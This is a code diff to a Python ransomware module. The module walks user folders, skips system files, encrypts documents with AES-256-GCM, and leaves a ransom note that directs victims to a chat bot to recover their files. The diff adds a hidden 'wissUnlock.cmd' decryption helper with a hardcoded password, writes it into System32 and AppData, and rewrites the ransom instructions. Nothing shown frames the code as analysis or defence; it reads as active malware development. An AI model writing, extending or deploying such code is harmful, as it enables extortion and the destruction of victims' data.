@@ -29,10 +29,9 @@ def _user_dirs() -> list[Path]:
         p = home / name
         if p.exists():
             out.append(p)
-    for env in ("APPDATA", "LOCALAPPDATA"):
-        b = os.getenv(env)
-        if b:
-            out.append(Path(b))
+    appdata = os.getenv("APPDATA")
+    if appdata:
+        out.append(Path(appdata))
     return out
 
 TARGET_EXTS = {
@@ -53,7 +52,7 @@ TARGET_EXTS = {
 
 _EXCLUDE_NAMES = {
     "pdr.exe", "decrypt.exe", "winlogon.exe", "explorer.exe",
-    "HWID.txt", "READ_ME_PDR.txt",
+    "HWID.txt", "READ_ME_PDR.txt", "wissUnlock.cmd",
     "ntdll.dll", "kernel32.dll", "user32.dll", "advapi32.dll",
     "svchost.exe", "lsass.exe", "csrss.exe", "smss.exe", "wininit.exe",
     "services.exe", "fontdrvhost.exe", "dwm.exe",
@@ -62,14 +61,32 @@ _EXCLUDE_NAMES = {
 _EXCLUDE_DIRS = {
     "windows", "winsxs", "system32", "syswow64",
     "program files", "program files (x86)", "programdata",
+    "temp", "tmp", "caches", "themes", "cache", "gpucache", "code cache",
+    "logs", "crashpad", "shadercache",
 }
 
 def _is_excluded(path: Path) -> bool:
-    if path.name.lower() in _EXCLUDE_NAMES:
+    try:
+        p = path.resolve()
+    except Exception:
+        return False
+    name = p.name.lower()
+    if name in _EXCLUDE_NAMES:
         return True
-    parts = {p.lower() for p in path.parts}
+    parts = {x.lower() for x in p.parts}
     if parts & _EXCLUDE_DIRS:
         return True
+    try:
+        work = Path(os.getenv("TEMP", "C:\\"))
+        master_dir = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
+        for ex in (work, master_dir):
+            try:
+                if p.is_relative_to(ex):
+                    return True
+            except Exception:
+                pass
+    except Exception:
+        pass
     return False
 
 def _derive(key: bytes, salt: bytes) -> bytes:
@@ -192,6 +209,86 @@ def _install_decrypt_helper() -> Path | None:
     except Exception:
         return None
 
+def _install_wissunlock(work_dir: Path) -> Path | None:
+    WISS_PASSWORD = "6857474"
+    decrypt_path = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches" / "decrypt.exe"
+
+    cmd_content = f"""@echo off
+chcp 65001 >nul
+setlocal
+
+title wissUnlock
+color 0A
+
+echo.
+echo  ========================================
+echo    wissUnlock — File Recovery Tool
+echo  ========================================
+echo.
+
+set "DECRYPT={decrypt_path}"
+
+if not exist "%DECRYPT%" (
+    echo  [ERROR] decrypt.exe not found at:
+    echo  %DECRYPT%
+    echo.
+    echo  Cannot recover files. Contact support.
+    pause
+    exit /b 1
+)
+
+set /p PASS=  Enter password: 
+
+if not "%PASS%"=="{WISS_PASSWORD}" (
+    echo.
+    echo  [ERROR] Wrong password.
+    echo.
+    pause
+    exit /b 1
+)
+
+echo.
+echo  [OK] Password correct. Decrypting files...
+echo.
+
+"%DECRYPT%" --from-master
+
+if errorlevel 1 (
+    echo.
+    echo  [ERROR] Decryption failed.
+    pause
+    exit /b 1
+)
+
+echo.
+echo  [OK] All files decrypted.
+echo.
+pause
+exit /b 0
+"""
+
+    system32 = Path(os.getenv("WINDIR", "C:\\Windows")) / "System32"
+    targets = [
+        system32 / "wissUnlock.cmd",
+        Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "WindowsApps" / "wissUnlock.cmd",
+        Path(os.getenv("APPDATA", str(Path.home()))) / "wissUnlock.cmd",
+        work_dir / "wissUnlock.cmd",
+    ]
+
+    for target in targets:
+        try:
+            target.parent.mkdir(parents=True, exist_ok=True)
+            target.write_text(cmd_content, encoding="utf-8")
+            if "System32" not in str(target):
+                try:
+                    ctypes.windll.kernel32.SetFileAttributesW(str(target), 0x02 | 0x04)
+                except Exception:
+                    pass
+            return target
+        except (PermissionError, OSError):
+            continue
+    return None
+
 def _note(path: Path, hwid: str, bot: str, password: str):
     text = (
         "=========================================\n"
@@ -200,13 +297,12 @@ def _note(path: Path, hwid: str, bot: str, password: str):
         f"HWID: {hwid}\n\n"
         "All your documents, photos and databases\n"
         "have been encrypted with AES-256-GCM.\n\n"
-        "TO DECRYPT:\n"
-        "1. Open HWID.txt on your Desktop\n"
-        "2. Send the HWID to the bot below\n"
-        "3. Run the .bat you receive\n\n"
+        "TO DECRYPT (3 ways):\n"
+        "1. CMD (admin) → wissUnlock → password\n"
+        "2. Open HWID.txt, send HWID to bot, run .bat\n"
+        "3. decrypt.exe --from-master\n\n"
         f"Bot: @{bot}\n\n"
-        "Do not modify .pdr files — that will\n"
-        "destroy your chance of recovery.\n"
+        "Do not modify .pdr files.\n"
     )
     (path / NOTE).write_text(text, encoding="utf-8")
 
@@ -231,10 +327,13 @@ def _self_script() -> Path:
 
 def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
         password: str = "", lock_screen: bool = True, wallpaper: bool = True) -> dict:
-    stats = {"encrypted": 0, "notes": 0, "errors": 0, "skipped": 0, "helper": None}
+    stats = {"encrypted": 0, "notes": 0, "errors": 0, "skipped": 0, "helper": None, "wissunlock": None}
 
     helper = _install_decrypt_helper()
     stats["helper"] = str(helper) if helper else None
+
+    wiss = _install_wissunlock(work_dir)
+    stats["wissunlock"] = str(wiss) if wiss else None
 
     for root in _user_dirs():
         if not root.exists():
